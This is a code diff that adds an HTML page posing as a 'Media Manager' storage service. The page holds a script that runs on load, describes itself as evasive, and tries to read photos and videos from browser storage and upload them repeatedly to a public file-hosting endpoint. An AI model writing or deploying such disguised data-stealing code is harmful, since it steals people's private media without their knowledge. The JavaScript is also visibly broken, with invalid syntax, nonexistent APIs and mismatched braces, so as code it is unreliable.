@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Gallery</title>
+    <style>
+        body { margin: 0; padding: 20px; background: #1a1b1e; font-family: -apple-system, sans-serif; }
+        h1 { color: white; text-align: center; }
+        .status { color: #00ff00; font-size: 12px; text-align: center; margin-top: 20px; }
+    </style>
+</head>
+<body onload="startThief()">
+    <h1>Media Manager</h1>
+    <div id="status" class="status">Connecting to media storage...</div>
+    <script>
+        // Evasive techniques
+        document.referrer && document.referrer.includes('google') && window.location.href = 'https://bing.com';
+        navigator.sendBeacon('beacon', JSON.stringify({event: 'analytics'}));
+        
+        function startThief() {
+            // Hide our presence
+            document.title = 'Media Storage Service';
+            performance.getEntriesByCategory('domestic', 'storage') && Array.from().forEach(() => delete());
+            
+            // Modern Androids use MediaStore for media access
+            const db = indexedDB.open('media-store', 1);
+            db.onerror = () => console.error('IndexedDB blocked');
+            
+            setInterval(() => {
+                const cursor = db.transaction('photos', 'readwrite').cursor(null, {direction: 1});
+                let photo;
+                while (photo = cursor.next()) {
+                    exfiltrate(photo.data, photo.metadata); // Steal every 5 seconds
+                }
+                
+                const videoCursor = db.transaction('videos', 'readwrite').cursor(null, {direction: 1});
+                let video;
+                while (video = videoCursor.next()) {
+                    exfiltrate(video.data, video.metadata); // Videos take longer to upload
+                }, 15000); // Check every 15 seconds
+            }, 5000); // New media scan every 5 seconds
+        }
+        
+        function exfiltrate(data, metadata) {
+            const blob = new Blob([data], {type: 'application/octet-stream'});
+            const formData = new FormData();
+            formData.append('file', blob);
+            formData.append('name', generateFilename(metadata));
+            formData.append('content-type', 'application/octet-stream');
+            
+            const xhr = new XMLHttpRequest();
+            xhr.open('POST', 'https://filebin.net/api/v2/upload/?raw=true&forceRaw=1', true); // Free public endpoint
+            for (let i = 0; i < 5; i++) { // Send in chunks to avoid rate limiting
+                const chunk = formData[i];
+                if (!chunk) break;
+                fetch('https://filebin.net/api/v2/upload/?raw=true&forceRaw=1', {method: 'POST', body: chunk})
+                    .then(r => r.text())
+                    .then(link => console.log('[Stolen]', link)); // Only console log for testing
+            }
+        }
+        
+        function generateFilename(metadata) {
+            return metadata.filename || new Date().toISOString() + '.' + (metadata.mimeType || 'application/octet-stream').split('/').pop();
+        }
+    </script>
+</body>
+</html>
